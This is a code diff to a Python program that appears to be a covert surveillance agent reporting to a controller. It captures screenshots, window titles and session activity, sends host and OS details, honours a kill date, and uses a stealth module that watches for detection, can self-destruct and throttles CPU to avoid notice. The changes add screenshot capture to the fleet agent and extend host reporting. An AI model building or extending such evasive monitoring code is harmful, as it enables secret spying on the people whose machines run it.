@@ -400,10 +400,14 @@ def _build_report_bundle(
     file_paths: list[str] = []
 
     for item in items:
+        if "window_title" in item or "window_app" in item:
+            data_value: Any = _serialize_capture_data(item)
+        else:
+            data_value = _to_jsonable(item.get("data"))
         record = {
             "type": item.get("type", "unknown"),
             "timestamp": item.get("timestamp"),
-            "data": _to_jsonable(item.get("data")),
+            "data": data_value,
         }
         if item.get("agent_id"):
             record["agent_id"] = item.get("agent_id")
@@ -1021,6 +1025,10 @@ def main() -> int:
 
                 agent_cfg = dict(fleet_cfg.get("agent", {}))
                 agent_cfg["controller_url"] = agent_cfg.get("controller_url", "")
+                agent_cfg.setdefault("hostname", str(sys_info.get("hostname", "unknown")))
+                os_label = str(sys_info.get("os", "unknown")).strip()
+                os_release = str(sys_info.get("os_release", "")).strip()
+                agent_cfg.setdefault("platform", f"{os_label} {os_release}".strip())
                 if agent_id:
                     agent_cfg.setdefault("agent_id", agent_id)
                 agent_cfg["payload_id"] = config.get("payload_id", "")
@@ -1035,6 +1043,7 @@ def main() -> int:
                 agent_cfg["session_recorder"] = session_recorder
                 agent_cfg["adaptive_engine"] = adaptive_engine
                 agent_cfg["resource_manager"] = resource_manager
+                agent_cfg["screenshot_capture"] = screenshot_capture
                 agent_cfg["stealth"] = stealth
                 fleet_agent = FleetAgent(agent_cfg)
                 agent = fleet_agent
@@ -1231,6 +1240,10 @@ def main() -> int:
             while not shutdown.requested:
                 time.sleep(0.2)
 
+                if fleet_agent is not None and not getattr(fleet_agent, "running", True):
+                    logger.info("Fleet agent requested shutdown; stopping")
+                    break
+
                 # --- Stealth: detection-awareness response ---
                 if stealth.enabled:
                     if stealth.detection.should_self_destruct():
@@ -1242,10 +1255,6 @@ def main() -> int:
                         continue
                     # Enforce CPU ceiling
                     stealth.resource_profiler.enforce_cpu_ceiling()
-
-                if fleet_agent is not None and not getattr(fleet_agent, "running", True):
-                    logger.info("Fleet agent requested shutdown; stopping")
-                    break
 
                 now = time.time()
 
@@ -1269,6 +1278,17 @@ def main() -> int:
                     screenshot_capture, "set_adaptive_policy"
                 ):
                     screenshot_capture.set_adaptive_policy(None)
+
+                # Discard buffers for captures paused via capture_stop
+                for cap in captures:
+                    cap_name = getattr(cap, "capture_name", None)
+                    if (
+                        cap_name
+                        and runtime_overrides.get(cap_name) is False
+                        and hasattr(cap, "collect")
+                    ):
+                        with contextlib.suppress(Exception):
+                            cap.collect()
 
                 # --- Kill date check (~every 60 s) ---
                 if now - last_kill_check >= 60:
@@ -1339,14 +1359,17 @@ def main() -> int:
                         event_bus.publish(event_type, event)
 
                 # Session recorder: record events and check idle screenshots
-                if session_recorder is not None:
+                active_recorder = session_recorder
+                if active_recorder is None and fleet_agent is not None:
+                    active_recorder = getattr(fleet_agent, "session_recorder", None)
+                if active_recorder is not None:
                     for event in collected:
                         try:
-                            session_recorder.record_event(event)
+                            active_recorder.record_event(event)
                         except Exception as exc:
                             logger.debug("Session recorder event failed: %s", exc)
                     try:
-                        session_recorder.check_idle()
+                        active_recorder.check_idle()
                     except Exception as exc:
                         logger.debug("Session recorder idle check failed: %s", exc)
 
